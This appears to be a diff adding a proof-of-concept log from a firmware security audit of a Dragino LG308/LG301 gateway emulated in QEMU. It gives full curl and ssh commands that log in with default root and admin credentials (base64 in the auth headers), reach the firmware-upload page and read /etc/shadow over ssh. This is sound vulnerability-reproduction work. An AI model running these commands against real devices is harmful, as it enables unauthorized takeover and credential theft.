@@ -1,0 +1,108 @@
+2026-12-28T19:39:36Z QEMU pid 3880774 http port 40147 ssh port 59649
+01-noauth-home: exit=0 0.0s 'HTTP/1.1 401 Authorization Required'
+02-root-default-home: exit=0 4.3s 'HTTP/1.1 200 OK'
+03-admin-default-firmware: exit=0 0.2s 'HTTP/1.1 200 OK'
+04-admin-default-upload-dummy: exit=0 0.4s 'HTTP/1.1 200 OK'
+05-control-root-wrong-password: exit=0 0.0s 'HTTP/1.1 401 Authorization Required'
+06-ssh-root-default: exit=0 1.0s '--- id ---'
+07-control-ssh-root-wrong-password: exit=255 0.8s ''
+{
+  "start_utc": "2026-12-28T19:39:36Z",
+  "qemu": "/usr/bin/qemu-system-mips -name B04-08-poc -M malta -cpu 24Kf -m 256M -smp 1 -accel tcg -nodefaults -display none -monitor none -no-reboot -serial file:/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Dragino/LG308_LG301__B04-08/poc/logs/emu/run/console.log -serial file:/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Dragino/LG308_LG301__B04-08/poc/logs/emu/run/observer.log -kernel /home/tangzhizhuo/datasets/kernels/mipseb/vmlinux-4.19.0-21-4kc-malta -initrd /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Dragino/LG308_LG301__B04-08/_work/repro/emu/guest.cpio -append 'console=ttyS0,115200 rdinit=/lab/start rootfstype=ramfs loglevel=7 panic=0' -nic user,model=pcnet,restrict=on,ipv6=off,net=10.130.1.0/24,host=10.130.1.2,hostfwd=tcp:127.0.0.1:40147-10.130.1.1:80,hostfwd=tcp:127.0.0.1:59649-10.130.1.1:22 -nic user,model=pcnet,restrict=on,ipv6=off,net=10.0.3.0/24 -pidfile /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Dragino/LG308_LG301__B04-08/_work/repro/emu/vm.pid",
+  "guest": "10.130.1.1",
+  "ports": {
+    "http": 40147,
+    "ssh": 59649
+  },
+  "kernel": "/home/tangzhizhuo/datasets/kernels/mipseb/vmlinux-4.19.0-21-4kc-malta",
+  "guest_cpio_sha256": "2d95c63584c171a177de7a6d25eeb3433ce909e9fb1f9890ff5f808914cf97e5",
+  "pid": 3880774,
+  "http_ready_after_s": 46.9,
+  "dropbear_banner": true,
+  "stop": "po probes done",
+  "end_utc": "2026-12-28T19:40:43Z",
+  "qemu_exitcode": 0,
+  "elapsed_s": 66.9,
+  "probes": [
+    {
+      "label": "01-noauth-home",
+      "utc": "2026-12-28T19:40:33Z",
+      "exit": 0,
+      "seconds": 0.0,
+      "first_line": "HTTP/1.1 401 Authorization Required",
+      "command": "/usr/bin/curl -q --noproxy '*' --http1.1 -i -sS --connect-timeout 5 --max-time 180 -H 'Host: 10.130.1.1' -H 'Connection: close' http://127.0.0.1:40147/cgi-bin/home.has",
+      "stdout": "01-noauth-home.stdout",
+      "stderr": "01-noauth-home.stderr"
+    },
+    {
+      "label": "02-root-default-home",
+      "utc": "2026-12-28T19:40:33Z",
+      "exit": 0,
+      "seconds": 4.3,
+      "first_line": "HTTP/1.1 200 OK",
+      "command": "/usr/bin/curl -q --noproxy '*' --http1.1 -i -sS --connect-timeout 5 --max-time 180 -H 'Host: 10.130.1.1' -H 'Connection: close' -H 'Authorization: Basic cm9vdDpkcmFnaW5v' http://127.0.0.1:40147/cgi-bin/home.has",
+      "stdout": "02-root-default-home.stdout",
+      "stderr": "02-root-default-home.stderr"
+    },
+    {
+      "label": "03-admin-default-firmware",
+      "utc": "2026-12-28T19:40:37Z",
+      "exit": 0,
+      "seconds": 0.2,
+      "first_line": "HTTP/1.1 200 OK",
+      "command": "/usr/bin/curl -q --noproxy '*' --http1.1 -i -sS --connect-timeout 5 --max-time 180 -H 'Host: 10.130.1.1' -H 'Connection: close' -H 'Authorization: Basic YWRtaW46ZHJhZ2lubw==' http://127.0.0.1:40147/cgi-bin/system-firmware.has",
+      "stdout": "03-admin-default-firmware.stdout",
+      "stderr": "03-admin-default-firmware.stderr"
+    },
+    {
+      "label": "04-admin-default-upload-dummy",
+      "utc": "2026-12-28T19:40:37Z",
+      "exit": 0,
+      "seconds": 0.4,
+      "first_line": "HTTP/1.1 200 OK",
+      "command": "/usr/bin/curl -q --noproxy '*' --http1.1 -i -sS --connect-timeout 5 --max-time 180 -H 'Host: 10.130.1.1' -H 'Connection: close' -H 'Authorization: Basic YWRtaW46ZHJhZ2lubw==' --form-string BUTTON=Upload -F 'uploadfile=@poc-dummy-upload.bin;filename=poc-dummy-upload.bin' http://127.0.0.1:40147/cgi-bin/system-firmware.has",
+      "stdout": "04-admin-default-upload-dummy.stdout",
+      "stderr": "04-admin-default-upload-dummy.stderr"
+    },
+    {
+      "label": "05-control-root-wrong-password",
+      "utc": "2026-12-28T19:40:38Z",
+      "exit": 0,
+      "seconds": 0.0,
+      "first_line": "HTTP/1.1 401 Authorization Required",
+      "command": "/usr/bin/curl -q --noproxy '*' --http1.1 -i -sS --connect-timeout 5 --max-time 180 -H 'Host: 10.130.1.1' -H 'Connection: close' -H 'Authorization: Basic cm9vdDpub3QtdGhlLXBhc3N3b3Jk' http://127.0.0.1:40147/cgi-bin/home.has",
+      "stdout": "05-control-root-wrong-password.stdout",
+      "stderr": "05-control-root-wrong-password.stderr"
+    },
+    {
+      "label": "06-ssh-root-default",
+      "utc": "2026-12-28T19:40:38Z",
+      "exit": 0,
+      "seconds": 1.0,
+      "first_line": "--- id ---",
+      "command": "setsid -w /usr/bin/ssh -v -p 59649 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o GlobalKnownHostsFile=/dev/null -o PubkeyAuthentication=no -o HostKeyAlgorithms=+ssh-rsa -o PubkeyAcceptedAlgorithms=+ssh-rsa -o PreferredAuthentications=password,keyboard-interactive -o NumberOfPasswordPrompts=1 -o ConnectTimeout=30 root@127.0.0.1 'echo \"--- id ---\"; id; echo \"--- /etc/shadow (live) ---\"; head -2 /etc/shadow; echo \"--- listening ---\"; netstat -lntp 2>/dev/null | grep -E \":(22|80) \"; echo \"--- release ---\"; grep -E \"RELEASE|ARCH\" /etc/openwrt_release; uname -r'",
+      "stdout": "06-ssh-root-default.stdout",
+      "stderr": "06-ssh-root-default.stderr"
+    },
+    {
+      "label": "07-control-ssh-root-wrong-password",
+      "utc": "2026-12-28T19:40:39Z",
+      "exit": 255,
+      "seconds": 0.8,
+      "first_line": "",
+      "command": "setsid -w /usr/bin/ssh -v -p 59649 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o GlobalKnownHostsFile=/dev/null -o PubkeyAuthentication=no -o HostKeyAlgorithms=+ssh-rsa -o PubkeyAcceptedAlgorithms=+ssh-rsa -o PreferredAuthentications=password,keyboard-interactive -o NumberOfPasswordPrompts=1 -o ConnectTimeout=30 root@127.0.0.1 id",
+      "stdout": "07-control-ssh-root-wrong-password.stdout",
+      "stderr": "07-control-ssh-root-wrong-password.stderr"
+    }
+  ],
+  "console_markers": [
+    "[    0.000000] Linux version 4.19.0-21-4kc-malta (debian-kernel@lists.debian.org) (gcc version 8.3.0 (Debian 8.3.0-6)) #1 SMP Debian 4.19.249-2 (2022-06-30)",
+    "[lab] insmod mii rc=0",
+    "[lab] insmod pcnet32 rc=0",
+    "[lab] insmod llc rc=0",
+    "[lab] insmod stp rc=0",
+    "[lab] insmod bridge rc=0",
+    "[   11.127801] procd: - init -"
+  ],
+  "qemu_left_with_tag": []
+}
